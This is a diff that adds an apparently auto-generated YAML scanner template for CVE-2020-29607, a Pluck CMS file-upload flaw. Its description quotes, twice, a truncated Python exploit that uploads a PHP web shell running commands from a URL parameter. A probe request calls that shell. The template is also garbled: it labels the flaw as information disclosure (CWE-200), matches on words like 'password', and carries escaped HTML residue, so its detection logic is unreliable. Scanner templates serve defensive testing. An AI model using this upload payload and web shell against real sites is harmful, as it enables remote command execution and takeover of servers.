@@ -1,0 +1,146 @@
+Id:
+VulnIde: 'vuln-Tss-5908'
+Name: 'CVE-2020-29607-pluck-cms pluck 危险类型文件的不加限制上传'
+CVEId: 'CVE-2020-29607'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/app/pluck-4.7.13/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/app/pluck-4.7.13/files/shell1.phar?a='
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      password
+      username
+      database
+      jdbc:
+      mysql://
+      配置
+      password=
+      DB_PASSWORD
+      api_key
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-200'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2020-29607-pluck-cms pluck 危险类型文件的不加限制上传
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EUTE-2020-29607%3C/h1%3E
+  %3Cp%3EUTE-2020-29607的漏洞利用%3C/p%3E
+  %3Ch3%3E用途%3C/h3%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240628/1719523802769625.png" alt="image"%3E%3C/p%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  #CVE-2020-29607 Pluck CMS
+  #n7y
+  import requests
+  import json
+  import sys
+  if len(sys.argv) < 4:
+   print("USAGE : pluck.py url password 'ls -la'")
+   exit()
+  elif len(sys.argv) > 4:
+   uri = sys.argv[1]
+   passwd = sys.argv[2]
+   c = ' '.join(sys.argv[3:])
+  else:
+   uri = sys.argv[1]
+   passwd = sys.argv[2]
+   c = sys.argv[3]
+  print(uri,passwd,c)
+  # uri = "http://10.10.112.96/app/pluck-4.7.13/"
+  # passwd = "password"
+  # c = "id"
+  p = "-----------------------------238813168421505725033606482379\nContent-Disposition: form-data; name=\"filefile\"; filename=\"shell1.phar\"\nContent-Type: application/octet-stream\n\n<?php system($_GET[\"a\"]); ?>\n\n\t\n\n\n-----------------------------238813168421505725033606482379\nContent-Disposition: form-data; name=\"submit\"\n\nUpload\n-----------------------------238813168421505725033606482379--"
+  s = requests.Session()
+  #check auth
+  url = uri+"/login.php"
+  h = url.split('//')[1].split('/')[0]
+  origin = '/'.join(url.split('/')[:3])
+  info = {
+      'cont1': passwd,
+      'bogu
+  
+  【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+  【语料来源】xsssql（xsssql/aid-10693）
+Solution: |-
+  关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=110693
+  https://github.com/0xN7y/CVE-2020-29607
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2020-29607-pluck-cms pluck 危险类型文件的不加限制上传
+    Description: |
+      【语料描述】CVE-2020-29607-pluck-cms pluck 危险类型文件的不加限制上传
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EUTE-2020-29607%3C/h1%3E
+      %3Cp%3EUTE-2020-29607的漏洞利用%3C/p%3E
+      %3Ch3%3E用途%3C/h3%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240628/1719523802769625.png" alt="image"%3E%3C/p%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      #CVE-2020-29607 Pluck CMS
+      #n7y
+      import requests
+      import json
+      import sys
+      if len(sys.argv) < 4:
+       print("USAGE : pluck.py url password 'ls -la'")
+       exit()
+      elif len(sys.argv) > 4:
+       uri = sys.argv[1]
+       passwd = sys.argv[2]
+       c = ' '.join(sys.argv[3:])
+      else:
+       uri = sys.argv[1]
+       passwd = sys.argv[2]
+       c = sys.argv[3]
+      print(uri,passwd,c)
+      # uri = "http://10.10.112.96/app/pluck-4.7.13/"
+      # passwd = "password"
+      # c = "id"
+      p = "-----------------------------238813168421505725033606482379\nContent-Disposition: form-data; name=\"filefile\"; filename=\"shell1.phar\"\nContent-Type: application/octet-stream\n\n<?php system($_GET[\"a\"]); ?>\n\n\t\n\n\n-----------------------------238813168421505725033606482379\nContent-Disposition: form-data; name=\"submit\"\n\nUpload\n-----------------------------238813168421505725033606482379--"
+      s = requests.Session()
+      #check auth
+      url = uri+"/login.php"
+      h = url.split('//')[1].split('/')[0]
+      origin = '/'.join(url.split('/')[:3])
+      info = {
+          'cont1': passwd,
+          'bogu
+      
+      【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+      【语料来源】xsssql（xsssql/aid-10693）
+    Solution: |
+      关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Information Disclosure (xsssql aid-10693)
+    Description: |
+      [Corpus] Information Disclosure in the component described by the article (aid-10693). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Disable debug and verbose errors, remove sensitive config/backup files, and minimize fields returned by APIs.
+    AffectedProducts: ""
